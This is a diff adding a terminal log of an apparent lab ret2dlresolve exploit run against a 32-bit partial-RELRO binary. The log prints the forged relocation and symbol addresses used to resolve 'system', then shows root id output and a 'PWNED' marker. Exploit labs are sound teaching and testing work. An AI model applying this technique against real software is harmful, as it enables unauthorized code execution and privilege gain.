@@ -1,0 +1,22 @@
+$ cd advanced/ret2dlresolve && AUTO=1 python3 exploit.py
+# returncode=0
+
+[*] Loading gadgets for '/lab/targets/main_partial_relro_32'
+[*] bss = 0x804c028, base = 0x804c828
+[*] VERSYM[0x464] = 0 -> version=NULL
+[*] fake reloc @ 0x804c838, fake sym @ 0x804c84c, "system" @ 0x804c85c
+[*] reloc_index = 0x44d4, r_info = 0x46407, st_name = 0x45b0
+[*] stage1 = 144 bytes, stage2 = 136 bytes
+[x] Starting local process '/lab/targets/main_partial_relro_32'
+[+] Starting local process '/lab/targets/main_partial_relro_32': pid 267
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 39B
+[x] Receiving all data: 59B
+[x] Receiving all data: 126B
+[*] Process '/lab/targets/main_partial_relro_32' stopped with exit code -11 (SIGSEGV) (pid 267)
+[+] Receiving all data: Done (126B)
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_ret2dlresolve
+qemu: uncaught target signal 11 (Segmentation fault) - core dumped
+
